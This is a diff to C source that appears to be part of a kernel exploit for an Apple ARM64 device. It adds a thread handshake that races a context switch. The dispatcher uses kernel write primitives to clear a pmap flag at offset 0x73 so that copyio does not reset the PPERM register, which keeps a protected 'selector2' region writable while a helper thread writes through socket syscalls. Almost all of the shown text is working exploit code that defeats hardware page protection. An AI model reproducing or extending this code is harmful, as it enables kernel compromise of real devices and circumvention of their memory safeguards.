@@ -62,6 +62,15 @@ static int gPaptHelperReady = 0;
 static int gPaptReqPending = 0;
 static int gPaptReqDone = 0;
 static PaptRequest gPaptReq;
+// Diag8 handshake: the helper signals stage 1 immediately after its wake
+// context switch has restored PPERM=0xb from [thread+0x1d8]. The dispatcher
+// then clears the pmap +0x73 bit0 so copyio's post-copy path (which resets
+// PPERM to 0x2020a52a302abae6) is skipped, before releasing the helper to
+// perform the socket syscall with selector2 still writable.
+static volatile int gPaptHelperStage = 0;
+static uint64_t gPaptPmapFlagAddr = 0;
+static uint64_t gPaptPmapFlagOff = 0;
+static uint64_t gPaptPmapFlagOn = 0;
 
 // Write to a normal kernel virtual mapping from the calling thread. Used to
 // patch the helper's saved PPERM in its thread_t (ordinary writable zone
@@ -116,26 +125,41 @@ static void papt_log_pmap(const char *tag, uint64_t thread)
 		(unsigned)((q70 >> 24) & 0xff), (unsigned)((q70 >> 40) & 0xff));
 }
 
-static int papt_patch_pmap_pperrm_flag(int verbose)
+static int papt_refresh_pmap_flag_cache(int verbose)
 {
 	if (!gPaptHelperKThread) return -1;
 	uint64_t map = 0;
 	uint64_t pmap = papt_thread_pmap(gPaptHelperKThread, &map);
 	if (!pmap) return -1;
 	uint64_t q = kread64(pmap + 0x70);
-	uint64_t want = q | (UINT64_C(1) << 24); // byte +0x73, bit0
-	int wr = 0;
-	if (want != q) {
-		wr = papt_write_virtual_direct(pmap + 0x70, &want, 8);
-		usleep(100);
-	}
-	uint64_t after = kread64(pmap + 0x70);
+	gPaptPmapFlagAddr = pmap + 0x70;
+	gPaptPmapFlagOff = q & ~(UINT64_C(1) << 24); // byte +0x73, bit0 clear
+	gPaptPmapFlagOn = gPaptPmapFlagOff | (UINT64_C(1) << 24);
 	if (verbose) {
-		termdiag("papt_pmap: patch map=%#llx pmap=%#llx q70=%#llx wanted=%#llx wr=%d readback=%#llx b73Before=%#x b73After=%#x",
-			map, pmap, q, want, wr, after,
-			(unsigned)((q >> 24) & 0xff), (unsigned)((after >> 24) & 0xff));
+		termdiag("papt_pmap: cache map=%#llx pmap=%#llx q70=%#llx on=%#llx off=%#llx b73Before=%#x",
+			map, pmap, q, gPaptPmapFlagOn, gPaptPmapFlagOff,
+			(unsigned)((q >> 24) & 0xff));
 	}
-	return ((after >> 24) & 1) ? 0 : -1;
+	return 0;
+}
+
+static int papt_write_pmap_pperrm_flag(int enable, int verify, int verbose)
+{
+	if (!gPaptPmapFlagAddr && papt_refresh_pmap_flag_cache(verbose) != 0) return -1;
+	uint64_t want = enable ? gPaptPmapFlagOn : gPaptPmapFlagOff;
+	int wr = papt_write_virtual_direct(gPaptPmapFlagAddr, &want, 8);
+	uint64_t after = verify ? kread64(gPaptPmapFlagAddr) : want;
+	if (verbose) {
+		termdiag("papt_pmap: write enable=%d addr=%#llx wanted=%#llx wr=%d readback=%#llx b73=%#x",
+			enable, gPaptPmapFlagAddr, want, wr, after,
+			(unsigned)((after >> 24) & 0xff));
+	}
+	return (((after >> 24) & 1) == (enable ? 1U : 0U)) ? 0 : -1;
+}
+
+static int papt_patch_pmap_pperrm_flag(int verbose)
+{
+	return papt_write_pmap_pperrm_flag(1, 1, verbose);
 }
 
 // Wait until the idle helper has actually blocked in the kernel, patch its
@@ -183,6 +207,14 @@ static void *papt_helper_main(void *arg)
 			pthread_cond_wait(&gPaptReqCond, &gPaptStateMutex);
 		}
 		gPaptReqPending = 0;
+		// The wake context switch restored PPERM=0xb from [thread+0x1d8]
+		// because pmap +0x73 bit0 was set. Signal the dispatcher and spin in
+		// userland (no syscalls) while it clears that bit, so copyio will
+		// not reset PPERM before the socket stores reach the alias.
+		__atomic_store_n(&gPaptHelperStage, 1, __ATOMIC_RELEASE);
+		while (__atomic_load_n(&gPaptHelperStage, __ATOMIC_ACQUIRE) != 2) {
+			__asm__ volatile("yield" ::: "memory");
+		}
 		PaptRequest reqCopy = gPaptReq;
 		pthread_mutex_unlock(&gPaptStateMutex);
 
@@ -303,12 +335,57 @@ static int papt_dispatch_chunks(PaptRequest *req)
 	pthread_mutex_lock(&gPaptStateMutex);
 	gPaptReq = *req;
 	gPaptReqDone = 0;
+	__atomic_store_n(&gPaptHelperStage, 0, __ATOMIC_RELEASE);
 	gPaptReqPending = 1;
 	pthread_cond_broadcast(&gPaptReqCond);
+	pthread_mutex_unlock(&gPaptStateMutex);
+
+	// Wait for the helper's wake context switch to restore PPERM=0xb from
+	// [thread+0x1d8] (pmap +0x73 bit0 is still set during this wait). Then
+	// clear that bit directly and release the helper immediately, keeping the
+	// flag=0 window as short as possible. No verify/logging here: the helper is
+	// spinning with PPERM=0xb and any preemption after the clear could restore
+	// another thread's PPERM on that CPU.
+	int stage1 = 0;
+	int cf = -1;
+	if (gPaptPmapFlagAddr) {
+		for (int i = 0; i < 200000; i++) {
+			if (__atomic_load_n(&gPaptHelperStage, __ATOMIC_ACQUIRE) == 1) {
+				stage1 = 1;
+				break;
+			}
+			usleep(50);
+		}
+		if (!stage1) {
+			termdiag("papt_dispatch: stage1 timeout stage=%d", gPaptHelperStage);
+		}
+		for (int i = 0; i < 4; i++) {
+			uint64_t off = gPaptPmapFlagOff;
+			cf = papt_write_virtual_direct(gPaptPmapFlagAddr, &off, 8);
+			if (cf == 0) break;
+			usleep(50);
+		}
+		if (cf != 0) {
+			termdiag("papt_dispatch: pmap flag clear failed cf=%d", cf);
+		}
+	}
+	__atomic_store_n(&gPaptHelperStage, 2, __ATOMIC_RELEASE);
+	// Give the helper a uncontended path to unlock the state mutex and start
+	// its socket syscalls without our lock acquisition forcing a slow path.
+	usleep(100);
+
+	pthread_mutex_lock(&gPaptStateMutex);
 	while (!gPaptReqDone) {
 		pthread_cond_wait(&gPaptDoneCond, &gPaptStateMutex);
 	}
 	int r = gPaptReq.result;
+	static int handshakeLogs = 0;
+	if (handshakeLogs < 16) {
+		uint64_t flagAfter = gPaptPmapFlagAddr ? kread64(gPaptPmapFlagAddr) : 0;
+		termdiag("papt_dispatch: handshake stage1=%d clear=%d flagAfter=%#llx b73=%#x",
+			stage1, cf, flagAfter, (unsigned)((flagAfter >> 24) & 0xff));
+		handshakeLogs++;
+	}
 	if (req->doLog) {
 		for (int i = 0; i < req->count; i++) {
 			termdiag("papt_write #%d returned pr=%d",
